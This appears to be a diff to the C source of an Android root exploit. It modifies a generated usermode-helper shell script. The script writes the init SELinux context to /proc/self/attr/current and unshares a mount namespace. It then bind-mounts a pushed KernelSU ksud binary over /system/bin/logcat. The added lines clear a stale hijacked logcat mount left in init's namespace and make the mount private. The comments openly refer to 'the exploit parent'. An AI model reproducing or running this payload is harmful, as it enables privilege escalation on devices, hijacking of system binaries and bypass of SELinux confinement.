@@ -1617,9 +1617,23 @@ static void write_umh_script(void)
         "enf=$(getenforce 2>/dev/null)\"\n"
         /* readiness marker first: the exploit parent polls for it */
         ": > /data/local/tmp/samtimer/umh-action.log\n"
+        /* An earlier run unshared without making / private, so its
+         * /system/bin/logcat bind mount propagated back into init's mount
+         * namespace and stayed there.  Once adb push replaces ksud, the
+         * leaked mount points at a deleted inode and a new mount --bind on
+         * that path fails ENOENT.  Clear any stale logcat bind first. */
+        "if grep -q ' /system/bin/logcat ' /proc/self/mountinfo 2>/dev/null; then\n"
+        "  echo '[umh] clearing stale /system/bin/logcat bind mount'\n"
+        "  umount /system/bin/logcat 2>&1 || umount -l /system/bin/logcat 2>&1\n"
+        "fi\n"
         /* KSU's sepolicy only lets init reach the ksud domain */
         "echo -n u:r:init:s0 > /proc/self/attr/current 2>/dev/null\n"
         "unshare -m sh -c '\n"
+        /* Keep this bind mount local to the private namespace: the
+         * namespace dies with this worker, so /system/bin/logcat must never
+         * be hijacked again in init's namespace. */
+        "  mount --make-rprivate / 2>/dev/null || { mount --make-private / "
+        "2>/dev/null || echo '[umh] WARN: mount make-private failed'; }\n"
         "  mount --bind /data/local/tmp/samtimer/ksud /system/bin/logcat "
         "|| { echo mount_failed; exit 11; }\n"
         "  echo \"[umh] bind mounted kdp\"\n"
